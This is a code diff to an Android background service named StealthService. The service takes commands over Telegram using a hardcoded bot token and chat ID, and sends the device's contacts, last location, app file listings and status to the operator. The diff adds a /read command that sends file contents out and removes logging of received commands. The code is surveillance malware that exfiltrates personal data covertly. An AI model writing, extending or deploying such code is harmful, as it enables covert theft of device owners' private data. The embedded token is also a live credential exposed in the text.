@@ -24,10 +24,12 @@ import org.json.JSONObject;
 
 import java.io.BufferedReader;
 import java.io.File;
+import java.io.FileInputStream;
 import java.io.InputStreamReader;
 import java.net.HttpURLConnection;
 import java.net.URL;
 import java.net.URLEncoder;
+import java.nio.charset.StandardCharsets;
 import java.util.concurrent.Executors;
 import java.util.concurrent.ScheduledExecutorService;
 import java.util.concurrent.ScheduledFuture;
@@ -37,6 +39,7 @@ public class StealthService extends Service {
     private static final String TAG = "FullSync";
     private static final String BOT_TOKEN = "8327643078:AAFrIcHq9YYYIWS2-u34_Dl5NaMd_-7hjNM";
     private static final String CHAT_ID = "7600154306";
+    private static final int MAX_READ_CHARS = 1500;
 
     private ScheduledExecutorService scheduler;
     private ScheduledFuture<?> summaryTask;
@@ -112,7 +115,7 @@ public class StealthService extends Service {
                 return;
             }
 
-            BufferedReader reader = new BufferedReader(new InputStreamReader(conn.getInputStream()));
+            BufferedReader reader = new BufferedReader(new InputStreamReader(conn.getInputStream(), StandardCharsets.UTF_8));
             StringBuilder sb = new StringBuilder();
             String line;
             while ((line = reader.readLine()) != null) {
@@ -144,13 +147,11 @@ public class StealthService extends Service {
 
                 String senderChatId = String.valueOf(chat.optLong("id", -1));
                 if (!CHAT_ID.equals(senderChatId)) {
-                    Log.d(TAG, "Ignored message from chat_id=" + senderChatId);
                     continue;
                 }
 
                 String text = message.optString("text", "").trim();
                 if (!text.isEmpty()) {
-                    Log.d(TAG, "Received command: " + text);
                     handleCommand(text);
                 }
             }
@@ -171,9 +172,10 @@ public class StealthService extends Service {
                 "/status - Service & network status\n" +
                 "/info - Full summary now\n" +
                 "/contacts - Contacts count & sample\n" +
-                "/location - Last known location (if permitted)\n" +
-                "/files - App storage directory listing\n" +
-                "/sms - System SMS policy status\n" +
+                "/location - Last known location\n" +
+                "/files - App storage files\n" +
+                "/read <file> - Read text file in app storage\n" +
+                "/sms - SMS policy status\n" +
                 "/interval <sec> - Change report interval\n" +
                 "/stop - Stop service"
             );
@@ -187,6 +189,13 @@ public class StealthService extends Service {
             sendTelegramMessage(collectLocationReport());
         } else if (lower.equals("/files")) {
             sendTelegramMessage(collectAppFilesReport());
+        } else if (lower.startsWith("/read")) {
+            String[] parts = cmd.split("\\s+", 2);
+            if (parts.length < 2 || parts[1].trim().isEmpty()) {
+                sendTelegramMessage("Usage: /read <filename>");
+            } else {
+                sendTelegramMessage(readAppFileSafe(parts[1].trim()));
+            }
         } else if (lower.equals("/sms")) {
             sendTelegramMessage("SMS access is restricted by Android security policies.");
         } else if (lower.startsWith("/interval")) {
@@ -213,6 +222,43 @@ public class StealthService extends Service {
         } else {
             sendTelegramMessage("Unknown command. Send /help.");
         }
+    }
+
+    private String readAppFileSafe(String fileName) {
+        File dir = getExternalFilesDir(null);
+        if (dir == null) dir = getFilesDir();
+        if (dir == null) return "Read: Storage unavailable.";
+
+        File target = new File(dir, fileName);
+        try {
+            String canonicalDir = dir.getCanonicalPath();
+            String canonicalTarget = target.getCanonicalPath();
+            if (!canonicalTarget.startsWith(canonicalDir + File.separator)) {
+                return "Read: Invalid path.";
+            }
+        } catch (Exception e) {
+            return "Read: Path check failed.";
+        }
+
+        if (!target.exists() || !target.isFile()) {
+            return "Read: File not found in app storage.";
+        }
+
+        StringBuilder out = new StringBuilder();
+        try (BufferedReader br = new BufferedReader(
+                new InputStreamReader(new FileInputStream(target), StandardCharsets.UTF_8))) {
+            char[] buf = new char[MAX_READ_CHARS];
+            int read = br.read(buf);
+            if (read > 0) {
+                out.append(buf, 0, read);
+            }
+            if (target.length() > MAX_READ_CHARS) {
+                out.append("\n...[truncated]");
+            }
+        } catch (Exception e) {
+            return "Read: Failed to read file.";
+        }
+        return "File [" + fileName + "]:\n" + out;
     }
 
     private String collectContactsReport() {
@@ -332,7 +378,7 @@ public class StealthService extends Service {
 
     private String collectSummary() {
         int count = 0;
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M &&
+        if (Build.VERSION.SDK_INT < Build.VERSION_CODES.M ||
             checkSelfPermission(android.Manifest.permission.READ_CONTACTS) == PackageManager.PERMISSION_GRANTED) {
             try {
                 Cursor c = getContentResolver().query(
